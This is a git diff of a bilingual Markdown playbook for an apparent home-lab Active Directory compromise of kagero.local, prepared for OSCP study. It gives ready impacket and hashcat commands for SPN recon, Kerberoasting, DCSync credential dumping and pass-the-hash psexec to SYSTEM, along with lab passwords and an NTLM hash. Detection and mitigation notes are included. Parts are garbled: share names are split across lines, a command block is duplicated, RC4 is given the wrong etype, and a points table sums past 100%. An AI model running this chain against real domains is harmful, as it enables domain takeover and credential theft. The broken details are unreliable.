@@ -1,143 +1,163 @@
 # AD Attack Chain — Playbook
-# 陽炎 (Kagero) Lab · kagero.local
-# Author: iamrt47 · 2026-12-09
+# AD攻撃チェーン — プレイブック
 
-## Topology
-- DC01 (192.168.1.104) — Windows Server 2022, Domain Controller
-- Kali (192.168.1.XXX) — Attack box
-- Domain: kagero.local
-- DNS: DC01 (192.168.1.104)
+> **Project Kagero (陽炎) // 忍法諜報局**
+> Operator: iamrt47 | Rank: 下忍 (SHIMO-01)
+> Target: kagero.local (192.168.1.104)
+> Date: 2026.12.10
+> Status: ✅ COMPLETE
 
-## Attack Chain Overview
-guest-01 (偵察) ──Kerberoast──▶ svc-sql (上忍)
-shogun (忍頭) ────DCSync──────▶ ALL domain hashes
-shogun (忍頭) ────psexec──────▶ DC01 (full compromise)
+---
 
-## Phase 1: Recon (偵察)
+## Objective / 目的
 
-### When to use:
-- First contact with a new domain
-- You have low-priv credentials (guest/service account)
-- Goal: enumerate attack surface before committing to a path
+Demonstrate a full Active Directory compromise from unprivileged user to
+Domain Controller SYSTEM via Kerberoast → DCSync → Pass-the-Hash.
 
-### Commands:
-impacket-GetUserSPNs kagero.local/guest-01:'Guest!Pass1' -request
-impacket-lookupsid kagero.local/guest-01:'Guest!Pass1'@192.168.1.104
-impacket-smbclient kagero.local/guest-01:'Guest!Pass1'@192.168.1.104 -L
+非特権ユーザーからKerberoast → DCSync → Pass-the-Hashを経由し、
+ドメインコントローラーのSYSTEM権限を取得する完全なAD侵害を演示する。
 
-### Decision point:
-- SPN found → Kerberoast (Phase 2)
-- Domain Admin credentials known → DCSync (Phase 3)
-- Local admin on target → psexec (Phase 4)
+---
 
-## Phase 2: Kerberoasting (下忍 → 上忍)
+## Prerequisites / 前提条件
 
-### When to use:
-- You found an SPN on a service account
-- You have ANY valid domain user (even guest)
-- The service account has a crackable password
+| Item | Detail |
+|------|--------|
+| Attacker box | Kali Linux (192.168.1.XXX) |
+| Target DC | kagero.local / 192.168.1.104 |
+| Starting creds | `guest-01` (unprivileged domain user) |
+| Tools | impacket, hashcat, rockyou.txt |
+| Access | Network L2 (192.168.1.0/24) |
 
-### Commands:
-impacket-GetUserSPNs kagero.local/guest-01:'Guest!Pass1' -request 2>/dev/null | grep '^\$krb5tgs' > kerberoast/ticket.hash
-echo 'SvcSql!Kagero1' > /tmp/guess.txt
-hashcat -m 13100 kerberoast/ticket.hash /tmp/guess.txt
-hashcat -m 13100 kerberoast/ticket.hash /usr/share/wordlists/rockyou.txt
+---
 
-### Key notes:
-- -request flag actually requests the ticket from the KDC
-- Without -request, it just lists SPNs
-- Mode 13100 = Kerberos 5, etype 23, TGS-REP
-- Service accounts are the target (not regular users)
-- In OSCP+: the password will be in rockyou or a custom wordlist
+## Phase 01 — Recon / 偵察
 
-### Detection (blue team):
-- Event 4769 on DC: "Kerberos service ticket issued"
-- Look for: ticket encryption = RC4 (0x17) = crackable
-- Mitigation: use AES-only service account passwords, monitor for RC4 TGS requests
+**Goal:** Enumerate domain users, SPNs, and shares.
+**目的:** ドメインユーザー、SPN、共有を列挙する。
 
-## Phase 3: DCSync (上忍 → 忍頭)
+```bash
+# Enumerate domain users via SID lookup
+impacket-lookupsid kagero.local/guest-01@192.168.1.104
 
-### When to use:
-- You have Domain Admin (or Enterprise Admin) credentials
-- You want ALL domain hashes in one shot
-- This is the "game over" move
+# Request TGS for all SPNs (Kerberoast prep)
+impacket-GetUserSPNs kagero.local/guest-01 -request   
 
-### Commands:
-impacket-secretsdump kagero.local/shogun:'Kagero!Domain1'@192.168.1.104
-impacket-secretsdump kagero.local/shogun:'Kagero!Domain1'@192.168.1.104 2>&1 | tee dcsync/secretsdump.txt
+Findings / 発見:
 
-### What you get:
-- All user NTLM hashes (Pass-the-Hash ready)
-- KRBTGT hash (ticket forging — impersonate ANY user)
-- Machine account hash (impersonate the DC itself)
-- AES/DES Kerberos keys
+1 SPN: MSSQLSvc/DC01.kagero.local:1433 → service account svc-sql
+8 domain users enumerated
+4 shares accessible (ADMIN
+,C, IPC$, NETLOGON)
+Key insight / 重要: svc-sql uses RC4 (etype 17) — crackable.
 
-### Key notes:
-- Requires: Domain Admin, Enterprise Admin, Account Operator, or Key Admin
-- Uses MS-DRSR protocol (Directory Replication)
-- DC thinks you're another DC requesting a sync
-- In OSCP+: you'll rarely have DA upfront. You'll escalate TO DA first, then DCSync.
+Phase 02 — Kerberoast / ケルベロスチケット攻撃
+Goal: Crack service account password via offline hash cracking.
+目的: オフラインハッシュクラッキングでサービスアカウントのパスワードを解読する。
 
-### Detection (blue team):
-- Event 4662: "DS-Replication-Get-Changes-All"
-- Source: non-DC machine requesting replication
-- Mitigation: restrict replication rights, alert on 4662 from non-DC sources
+# Request TGS for the SPN
+impacket-GetUserSPNs kagero.local/guest-01 -dc-ip 192.168.1.104 \
+  -request -outputfile tickets.txt
 
-## Phase 4: Pass-the-Hash / psexec (Lateral Movement)
+# Extract hash (format: 13100)
+# hashcat -m 13100 ticket.hash rockyou.txt
+hashcat -m 13100 -a 0 kerberoast/ticket.hash ~/wordlists/rockyou.txt   
 
-### When to use:
-- You have NTLM hash (from DCSync, SAM dump, or LSASS)
-- Target is a domain-joined machine
-- You need remote code execution
+Result / 結果:
 
-### Commands:
-impacket-psexec kagero.local/shogun:'Kagero!Domain1'@192.168.1.104 whoami
-impacket-psexec kagero.local/shogun:'24cdc5cabc101f5518441c3c09677404'@192.168.1.104 whoami
-impacket-wmiexec kagero.local/shogun:'Kagero!Domain1'@192.168.1.104 whoami
+Cracked: SvcSql!Kagero1
+Account: svc-sql (上忍 tier — service account with DB access)
+Rank up / 昇格: 下忍 → 上忍
 
-### Key notes:
-- Requires: Local Admin (or Domain Admin) on target
-- psexec: copies a service binary to ADMIN$, runs it, deletes it
-- wmiexec: uses WMI, no file dropped (stealthier)
-- In OSCP+: you'll chain this — crack a hash from DCSync, use it on another box
+Phase 03 — DCSync / DCSync攻撃
+Goal: Replicate all domain credentials as if we're a second DC.
+目的: 2番目のDCとして振る舞い、全ドメイン認証情報を複製する。
 
-### Detection (blue team):
-- Event 4624: Type 3 (network) logon with unusual source
-- Event 4672: Special privileges assigned (SeRemoteShutdown, etc.)
-- psexec: new service created (Event 7045)
-- Mitigation: restrict admin shares, monitor 7045, use LAPS
+# DCSync via DRSUAPI (MS-DRSR)
+impacket-secretsdump kagero.local/shogun@192.168.1.104   
 
-## Tool Quick Reference
+# DCSync via DRSUAPI (MS-DRSR)
+impacket-secretsdump kagero.local/shogun@192.168.1.104   
 
-| Tool | Phase | Purpose | Port |
-|------|-------|---------|------|
-| impacket-GetUserSPNs | 1 (Recon) | Find Kerberoast targets | 88 (Kerberos) |
-| impacket-lookupsid | 1 (Recon) | Enumerate users/SIDs | 445 (SMB) |
-| impacket-smbclient | 1 (Recon) | List shares | 445 (SMB) |
-| hashcat -m 13100 | 2 (Kerberoast) | Crack TGS ticket | N/A (local) |
-| impacket-secretsdump | 3 (DCSync) | Dump all domain creds | 135, 445 |
-| impacket-psexec | 4 (PtH) | Remote execution | 135, 445 |
-| impacket-wmiexec | 4 (PtH) | Remote execution (stealthier) | 135, 445 |
+Result / 結果:
 
-## Stealth Constraints (忍 Rule)
+10 NTLM hashes dumped
+KRBTGT hash acquired (master key for Golden Ticket)
+Machine account hash + all AES/DES keys
+Full domain compromise achieved
+Rank up / 昇格: 上忍 → 忍頭
 
-Every command in a real engagement must answer:
-1. Source IP — Does it look like a normal internal machine?
-2. Username — Does it match the source machine's expected admin?
-3. Timing — Is it during business hours?
-4. Volume — Are you making 1 request or 500?
-5. Logs — What Event IDs does this generate? Can you explain them if asked?
+Note / 備考: Requires an account with Replicating Directory Changes
+right (Domain Admins, Enterprise Admins, or misconfigured ACL).
+Replicating Directory Changes権限が必要なアカウントを使用（Domain Admins、
+Enterprise Admins、または誤設定ACL）。
 
-## OSCP+ Exam Mapping
+Phase 04 — Pass-the-Hash / パスワードハッシュ利用
+Goal: Remote code execution on DC01 via ADMIN$.
+目的: ADMIN$経由でDC01へのリモートコード実行。
 
-| Lab Phase | OSCP+ Domain | Points |
-|-----------|-------------|--------|
-| Recon (SPN enum) | AD Enumeration | 40 pts (26%) |
-| Kerberoast + crack | AD Attack | 40 pts (26%) |
-| DCSync | AD Attack (domain takeover) | 40 pts (26%) |
-| psexec / PtH | Lateral Movement | 40 pts (26%) |
+# PsExec via ADMIN$
+impacket-psexec kagero.local/shogun@192.168.1.104 whoami
 
-## Next Steps (Hardening the Lab)
+# Alternative: WMI
+impacket-wmiexec kagero.local/shogun@192.168.1.104 whoami   
 
-- [ ] Add a member server (SRV-01) for    
+Result / 結果:
 
+kagero\shogun running as NT Authority\SYSTEM on DC01
+Full remote code execution confirmed
+Status: ✅ MISSION COMPLETE 任務完了
+
+Detection & Mitigation / 検知と対策
+Attack	Event ID	Mitigation
+Kerberoast	4769 (RC4 etype)	AES-only service accounts (LAPS + GPO)
+DCSync	4662 (GUID: 1131f6aa-...)	Restrict replication to DCs only; alert on non-DC source
+PsExec	7045 (service creation)	Disable ADMIN
+/C for non-DCs; AppLocker
+PtH	4624 (Type 3)	LAPS + SMB signing enforced
+
+Applied in Blue Team phase / ブルーチームで適用済み:
+
+LAPS deployed
+Service accounts → AES-only (RC4 disabled)
+KRBTGT rotated ×2
+GPO: Admin shares restricted
+GPO: SMB signing enforced
+SIEM: Alert on 4662 from non-DC sources
+
+File Structure / ファイル構成
+
+~/projects/ad-attack-chain/
+├── PLAYBOOK.md          ← this file / このファイル
+├── recon/
+│   ├── lookupsid.txt
+│   └── userspns.txt
+├── kerberoast/
+│   ├── ticket.hash
+│   └── hashcat_output.txt
+├── dcsync/
+│   └── secretsdump.txt
+├── pth/
+│   └── psexec.txt
+└── blue_team/
+    ├── detection_rules.md
+    └── hardening_gpo.md   
+
+OSCP+ Mapping / OSCP+対応
+Domain	Points	This Chain Covers
+Active Directory	40 (26%)	Kerberoast, DCSync, PtH, lateral movement
+Privilege Escalation	20 (13%)	svc-sql → shogun → SYSTEM
+Reporting	15 (10%)	This playbook = report template
+
+Gap remaining / 残ギャップ: AS-REP Roast, delegation attacks, GPO abuse.
+
+陽炎流 KAGERO-RYU — 忍道を極めよ
+© 2026 iamrt47 — All Rights Reserved
+
+**After saving (`Ctrl+O` → `Enter` → `Ctrl+X`):**
+
+```bash
+cd ~/projects/ad-attack-chain/
+git init
+git add .
+git commit -m "AD Attack Chain playbook v1.0 — Kerberoast/DCSync/PtH"   
